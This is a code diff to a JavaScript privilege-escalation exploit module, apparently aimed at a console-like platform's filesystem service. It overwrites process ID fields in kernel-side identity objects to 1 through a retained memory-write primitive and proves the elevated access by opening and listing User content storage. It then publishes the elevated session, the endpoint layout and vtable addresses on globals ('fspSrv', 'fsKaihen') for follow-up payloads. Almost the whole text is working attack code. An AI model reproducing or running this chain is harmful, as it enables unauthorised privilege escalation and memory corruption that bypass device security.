+                                                       "before " + target.name + " write");
 
-                if (!AnalysisBytes.equal(promotedRead,
-                                         verifiedField.expectedPromotedBytes) ||
+            if (!AnalysisBytes.equal(immediatelyBefore,
+                                     target.beforeBytes)) {
+                throw new Error(target.name + " changed before its PID write");
+            }
+
+            await retainedWriteMemory(pidAddress, u64Bytes(1n),
+                                      "retained PID write " + target.name);
+            const after = await readObject(target,
+                                           "after " + target.name + " write");
+            const exactPromoted = AnalysisBytes.equal(after,
+                                                      target.expectedPromotedBytes);
+
+            if (!exactPromoted) {
+                throw new Error(target.name + " write did not produce the exact expected object");
+            }
+        }
+
+        // ----- Phase 4: Verify the promoted identity objects -----
+        for (let vi = 0; vi < fields.length; vi++) {
+            const verifiedField = fields[vi];
+            const promotedRead = await readObject(verifiedField,
+                                                  "promoted verification");
+
+            if (!AnalysisBytes.equal(promotedRead,
+                                     verifiedField.expectedPromotedBytes) ||
                 AnalysisBytes.readU64LE(promotedRead,
                                         verifiedField.pidOffset) !== 1n) {
-                    throw new Error(verifiedField.name + " PID=1 full-object verification failed");
-                }
+                throw new Error(verifiedField.name + " PID=1 full-object verification failed");
             }
-            outcome.promoted = true;
-            // -- Phase 5: Open User content storage and list root ----------------
-            var openPacket = allocPage(0x2000);
-            var openReply = sendDomainCmd(domainSession.handle,
-                                          domainSession.rootObj, 110, openPacket,
-                                          function() {
-                                              write32(openPacket + 0x30n, 1n);
-                                          }, 4);
-            outcome.openTransport = openReply.transport;
-            outcome.openResult = openReply.result;
-            outcome.openObjects = openReply.objCount;
-            var fsObjects = openReply.ok
-                ? readDomainObjects(openPacket, openReply.objCount, 0) : [];
-            contentFsObjectIds = fsObjects;
+        }
+        outcome.promoted = true;
+        // ----- Phase 5: Prove access to User content storage -----
+        const openPacket = allocPage(0x2000);
+        const openReply = sendDomainCmd(domainSession.handle,
+                                        domainSession.rootObj, 110, openPacket,
+                                        function() {
+                                            write32(openPacket + 0x30n, 1n);
+                                        }, 4);
+        outcome.openTransport = openReply.transport;
+        outcome.openResult = openReply.result;
+        outcome.openObjects = openReply.objCount;
+        let fsObjects;
 
-            if (!openReply.ok || openReply.transport !== 0 ||
+        if (openReply.ok) {
+            fsObjects = readDomainObjects(openPacket, openReply.objCount, 0);
+        } else {
+            fsObjects = [];
+        }
+
+        contentFsObjectIds = fsObjects;
+
+        if (!openReply.ok || openReply.transport !== 0 ||
             openReply.result !== 0 || openReply.objCount !== 1) {
-                throw new Error("final User content-storage open failed");
-            }
-
-            if (fsObjects.length !== 1 || !fsObjects[0]) {
-                throw new Error("OpenContentStorageFileSystem returned no IFileSystem object");
-            }
-
-            outcome.openedUserFs = true;
-
-            contentFsHandle = cloneObject(domainSession.handle, fsObjects[0]);
-
-            if (!contentFsHandle) {
-                throw new Error("could not clone the returned User content filesystem");
-            }
-
-            var listing = ipcListDirectory(contentFsHandle, "/", 3);
-            outcome.listCount = listing.entries.length;
-            outcome.listedUserRoot = listing.error === 0;
-            outcome.listTransport = listing.readTransport;
-            outcome.listResult = listing.error;
-            outcome.listEntriesRead = listing.entriesRead;
-
-            if (listing.error !== 0) {
-                throw new Error("User content-storage root listing failed");
-            }
-
-            outcome.userStorageTestPassed = true;
-            /* Public handoff: the loader exposes this verified elevated session to follow-up payloads. */
-            globalThis.fspSrv = domainSession;
-            promotedSessionRetained = true;
-            outcome.promotionRetained = true;
-
+            throw new Error("final User content-storage open failed");
         }
 
-        async function closeUserStorage() {
-            if (contentFsHandle) {
-                try {
-                    closeHandle(contentFsHandle);
-                } catch (error) {}
-                contentFsHandle = 0;
-            }
-
-            for (const objectId of contentFsObjectIds) {
-                try {
-                    closeDomainObject(domainSession.handle, objectId);
-                } catch (error) {}
-            }
-            contentFsObjectIds = [];
-            outcome.contentFsHandleClosed = true;
-            outcome.contentFsDomainObjectClosed = true;
-            await log("PROMOTION: User storage closed before downstream start");
+        if (fsObjects.length !== 1 || !fsObjects[0]) {
+            throw new Error("OpenContentStorageFileSystem returned no IFileSystem object");
         }
 
-        // -- Phase 6: Run dependent stages while elevated --------------------
-        if (typeof input.onElevated === "function") {
-            outcome.downstreamStarted = true;
-            downstreamSafeToRestore = false;
-            outcome.downstream = await input.onElevated({
-                noPromotion: !!config.skipPidPromotion,
-                domainSession,
-                savedHandle: input.savedHandle || addressCopy.savedHandle,
-                candidateHandle,
-                addressPlan,
-                domainLayout: verifiedIdentityTargets.domainLayout,
-                readFsMemory: (address, length, stageName) =>
-                    retainedReadMemory(address, length,
-                                       stageName || "dependent FS read"),
-                writeFsMemoryUnverified: (address, bytes, stageName) =>
-                    retainedWriteMemoryUnverified(address, bytes,
-                                                  stageName || "dependent FS one-shot write"),
-                compareWriteFsMemory,
-                releaseRetainedEndpoint: retireRetainedEndpoint,
-                closeUserStorage: closeUserStorage,
-                identityObjects: fields.map(function(field) {
-                    return {name: field.name, object: field.object,
-                        objectSize: field.objectSize, pidOffset: field.pidOffset,
-                        pid: field.before,
-                        originalBytes: field.beforeBytes.slice(),
-                        promotedBytes: field.expectedPromotedBytes.slice()};
-                })
-            });
-            outcome.downstreamCompleted = !!outcome.downstream?.completed;
-            downstreamSafeToRestore = !!outcome.downstream?.safeToRestore;
+        outcome.openedUserFs = true;
 
-            if (!outcome.downstreamCompleted || !downstreamSafeToRestore) {
-                throw new Error("dependent stages did not prove a safe handoff for PID restoration");
-            }
+        contentFsHandle = cloneObject(domainSession.handle, fsObjects[0]);
+
+        if (!contentFsHandle) {
+            throw new Error("could not clone the returned User content filesystem");
         }
+
+        const listing = ipcListDirectory(contentFsHandle, "/", 3);
+        outcome.listCount = listing.entries.length;
+        outcome.listedUserRoot = listing.error === 0;
+        outcome.listTransport = listing.readTransport;
+        outcome.listResult = listing.error;
+        outcome.listEntriesRead = listing.entriesRead;
+
+        if (listing.error !== 0) {
+            throw new Error("User content-storage root listing failed");
+        }
+
+        outcome.userStorageTestPassed = true;
+        /* Follow-up payloads use the retained handle and the whole verified
+           layout to re-arm the memory view and bound their reads: the capture
+           bounds and the table anchors are what let a chain check a pointer
+           before it dereferences it. */
+        globalThis.fsMemory = {
+            candidateHandle,
+            storageSize: addressPlan.storageSize,
+            endpoint: {
+                array: retainedEndpoint.array,
+                owner: retainedEndpoint.owner,
+                arrayLength: retainedEndpoint.arrayLength,
+                dataOffset: retainedEndpoint.dataOffset,
+                dataEntryOffset: retainedEndpoint.dataEntryOffset,
+                scratchOffset: retainedEndpoint.scratchOffset
+            },
+            domainLayout: verifiedIdentityTargets.domainLayout
+        };
+        /* Public handoff: this verified elevated session is what follow-up payloads get. */
+        globalThis.fspSrv = domainSession;
+        // Retained-boot snapshot for follow-up payloads (kaiHEN start): the
+        // two-bucket endpoint re-arms from the candidate IStorage alone, and
+        // the domain layout provides the table/manager/root vtable addresses.
+        globalThis.fsKaihen = {
+            domainSession: {handle: domainSession.handle, rootObj: domainSession.rootObj},
+            candidateHandle: candidateHandle,
+            storageSize: addressPlan.storageSize,
+            endpoint: retainedEndpoint ? {
+                array: retainedEndpoint.array, owner: retainedEndpoint.owner,
+                arrayLength: retainedEndpoint.arrayLength,
+                dataOffset: retainedEndpoint.dataOffset,
+                dataEntryOffset: retainedEndpoint.dataEntryOffset,
+                scratchOffset: retainedEndpoint.scratchOffset
+            } : null,
+            domainLayout: verifiedIdentityTargets.domainLayout ? {
+                domainId: verifiedIdentityTargets.domainLayout.domainId,
+                entry: verifiedIdentityTargets.domainLayout.entry,
+                domain: verifiedIdentityTargets.domainLayout.domain,
+                object: verifiedIdentityTargets.domainLayout.object,
+                manager: verifiedIdentityTargets.domainLayout.manager,
+                table: verifiedIdentityTargets.domainLayout.table,
+                rootVptr: verifiedIdentityTargets.domainLayout.rootVptr,
+                captureStart: verifiedIdentityTargets.domainLayout.captureStart,
+                captureEnd: verifiedIdentityTargets.domainLayout.captureEnd
+            } : null,
+            identityObjects: fields.map(function(field) {
+                return {name: field.name, object: field.object,
+                    objectSize: field.objectSize, pidOffset: field.pidOffset,
+                    pid: Number(field.before)};
+            })
+        };
+        promotedSessionRetained = true;
+        outcome.promotionRetained = true;
+
     } catch (error) {
         outcome.error = error.message;
     } finally {
-        // -- Cleanup: close User FS handle -----------------------------------
+        // ----- Cleanup: close the User filesystem handle -----
         if (contentFsHandle) {
             try {
-                var fsClose = Number(closeHandle(contentFsHandle)) >>> 0;
+                const fsClose = Number(closeHandle(contentFsHandle)) >>> 0;
                 outcome.fsCloseResult = fsClose;
                 outcome.contentFsHandleClosed = fsClose === 0;
             } catch (error) {
@@ -905,22 +944,17 @@ export async function runPromotionAndUserStorageProbe(input) {
             outcome.retainedEndpointActive = retainedEndpointReady;
             outcome.restoreFailureDetails = [];
         } else {
-            // -- Cleanup: restore original PID values ----------------------------
-            var restoreOk = true;
-            var restoreFailureDetails = [];
+            // ----- Cleanup: restore the original PID values -----
+            let restoreOk = true;
+            const restoreFailureDetails = [];
 
-            if (retainedEndpointReady && !downstreamSafeToRestore) {
-                restoreOk = false;
-                restoreFailureDetails.push("dependent-stages-left-live-state-unverified");
-                addressCopy = {...addressCopy, workerStateSafe: false,
-                    retainedEndpointUnsafe: true};
-            } else if (retainedEndpointReady) {
-                var restoreStates = new Array(fields.length);
-                for (var ci = 0; ci < fields.length; ci++) {
-                    var checkField = fields[ci];
+            if (retainedEndpointReady) {
+                const restoreStates = new Array(fields.length);
+                for (let ci = 0; ci < fields.length; ci++) {
+                    const checkField = fields[ci];
                     try {
-                        var checkedBytes = await readObject(checkField,
-                                                            "retained restore check");
+                        const checkedBytes = await readObject(checkField,
+                                                              "retained restore check");
 
                         if (AnalysisBytes.equal(checkedBytes,
                                                 checkField.beforeBytes)) {
@@ -941,16 +975,16 @@ export async function runPromotionAndUserStorageProbe(input) {
                     }
                 }
 
-                for (var ri = fields.length - 1; ri >= 0; ri--) {
-                    var restoreField = fields[ri];
+                for (let ri = fields.length - 1; ri >= 0; ri--) {
+                    const restoreField = fields[ri];
 
                     if (restoreStates[ri] !== "promoted") {
                         continue;
                     }
 
                     try {
-                        var currentForRestore = await readObject(restoreField,
-                                                                 "retained restore target check");
+                        const currentForRestore = await readObject(restoreField,
+                                                                   "retained restore target check");
 
                         if (!restoreField.expectedPromotedBytes ||
                             !AnalysisBytes.equal(currentForRestore,
@@ -963,10 +997,10 @@ export async function runPromotionAndUserStorageProbe(input) {
                         await retainedWriteMemory(restoreField.object + restoreField.pidOffset,
                                                   u64Bytes(restoreField.before),
                                                   "retained PID restoration " + restoreField.name);
-                        var restoredBytes = await readObject(restoreField,
-                                                             "retained restore readback");
-                        var exactRestore = AnalysisBytes.equal(restoredBytes,
-                                                               restoreField.beforeBytes);
+                        const restoredBytes = await readObject(restoreField,
+                                                               "retained restore readback");
+                        const exactRestore = AnalysisBytes.equal(restoredBytes,
+                                                                 restoreField.beforeBytes);
 
                         if (!exactRestore) {
                             restoreOk = false;
@@ -985,12 +1019,12 @@ export async function runPromotionAndUserStorageProbe(input) {
                     }
                 }
 
-                for (var fi = 0; fi < fields.length; fi++) {
+                for (let fi = 0; fi < fields.length; fi++) {
                     try {
-                        var finalBytes = await readObject(fields[fi],
-                                                          "final retained restore verification");
-                        var exact = AnalysisBytes.equal(finalBytes,
-                                                        fields[fi].beforeBytes);
+                        const finalBytes = await readObject(fields[fi],
+                                                            "final retained restore verification");
+                        const exact = AnalysisBytes.equal(finalBytes,
+                                                          fields[fi].beforeBytes);
 
                         if (!exact) {
                             restoreOk = false;
@@ -1020,12 +1054,12 @@ export async function runPromotionAndUserStorageProbe(input) {
                         workerStateSafe: false,
                         retainedEndpointUnsafe: true};
                 } else {
-                    for (var oi = 0; oi < fields.length; oi++) {
+                    for (let oi = 0; oi < fields.length; oi++) {
                         try {
-                            var originalRead = await readObject(fields[oi],
-                                                                "no-write failure inspection", addressPlan);
-                            var unchanged = AnalysisBytes.equal(originalRead,
-                                                                fields[oi].beforeBytes);
+                            const originalRead = await readObject(fields[oi],
+                                                                  "no-write failure inspection", addressPlan);
+                            const unchanged = AnalysisBytes.equal(originalRead,
+                                                                  fields[oi].beforeBytes);
 
                             if (!unchanged) {
                                 restoreOk = false;
@@ -1047,6 +1081,7 @@ export async function runPromotionAndUserStorageProbe(input) {
             outcome.restoreFailureDetails = restoreFailureDetails;
             outcome.retainedEndpointActive = retainedEndpointReady;
         }
+
     }
 
     outcome.addressCopy = addressCopy;
@@ -1065,10 +1100,31 @@ export async function runPromotionAndUserStorageProbe(input) {
             AnalysisBytes.readU64LE(before, 0x18) !== 0n ||
             AnalysisBytes.readU64LE(before, 0x20) !== 0n ||
             AnalysisBytes.readU64LE(before, 0x28) !== 0n ||
-            !isSafeCacheTail(before, 0x30);
+            !isSafeCacheTailOrCleanEntries(before, 0x30,
+                                           Number(arrayPlan.storageSize));
     }
 
     return outcome;
+}
+
+/** Emit the FS-GEO block through the retained endpoint; verbose callers only, never throws. */
+async function logGeometrySnapshot({read, rootVptr, arrayAddress, features, readCounters}) {
+    let lines;
+
+    try {
+        const snapshot = await collectPrePromotionGeometry({
+            read, rootVptr, arrayAddress, features, readCounters
+        });
+
+        lines = formatPrePromotionGeometryLines(snapshot, "pre-promotion");
+    } catch (error) {
+        await log("FS-GEO: snapshot failed · " + String(error?.message || error));
+        return;
+    }
+
+    for (let index = 0; index < lines.length; index++) {
+        await log(lines[index]);
+    }
 }
 
 function closeDomainObject(sessionHandle, objectId) {
@@ -1135,19 +1191,6 @@ function isInvalidRetainedWriteRange(state, address, bytes) {
         address < 0x100000000 || address + bytes.length >= 0x8000000000;
 }
 
-function isInvalidUnverifiedRetainedWriteRange(state, address, bytes) {
-    return !state || !state.canonical || !Number.isSafeInteger(address) ||
-        !bytes || bytes.length <= 0 || bytes.length > 0x100 ||
-        address < 0x100000000 || address + bytes.length >= 0x8000000000;
-}
-
-function hasInvalidWriteSnapshots(address, expectedBefore, expectedAfter) {
-    return !Number.isSafeInteger(address) || !Array.isArray(expectedBefore) ||
-        !Array.isArray(expectedAfter) || expectedBefore.length === 0 ||
-        expectedBefore.length !== expectedAfter.length ||
-        expectedBefore.length > 0x100;
-}
-
 function isInvalidRetainedEndpointLayout(layout) {
     return !layout || !Number.isSafeInteger(layout.array) ||
         !Number.isSafeInteger(layout.owner) ||
@@ -1201,11 +1244,31 @@ function isInvalidPromotionProbePrerequisites(domainSession, verifiedIdentityTar
         !addressPlan.lowerWindow;
 }
 
-function hasInvalidIdentityFieldSnapshot(field) {
-    return !field.beforeBytes ||
-        field.beforeBytes.length !== field.objectSize ||
-        !RootLayout.isCanonicalPointer(BigInt(field.object)) ||
-        field.pidOffset < 0 || field.pidOffset + 8 > field.objectSize ||
-        AnalysisBytes.readU64LE(field.beforeBytes,
-                                field.pidOffset) !== field.before;
+function describeInvalidIdentityFieldSnapshot(field) {
+    if (!field.beforeBytes) {
+        return "missing-before-bytes";
+    }
+
+    if (field.beforeBytes.length !== field.objectSize) {
+        return "bytes=" + field.beforeBytes.length + " size=" + field.objectSize;
+    }
+
+    if (!RootLayout.isCanonicalPointer(BigInt(field.object))) {
+        return "object-not-canonical";
+    }
+
+    if (field.pidOffset < 0 || field.pidOffset + 8 > field.objectSize) {
+        return "pid-offset=0x" + field.pidOffset.toString(16) +
+            " size=" + field.objectSize;
+    }
+
+    const storedPid = AnalysisBytes.readU64LE(field.beforeBytes,
+                                              field.pidOffset);
+
+    if (storedPid !== field.before) {
+        return "stored-pid=0x" + storedPid.toString(16) +
+            " expected-pid=0x" + BigInt(field.before).toString(16);
+    }
+
+    return null;
 }
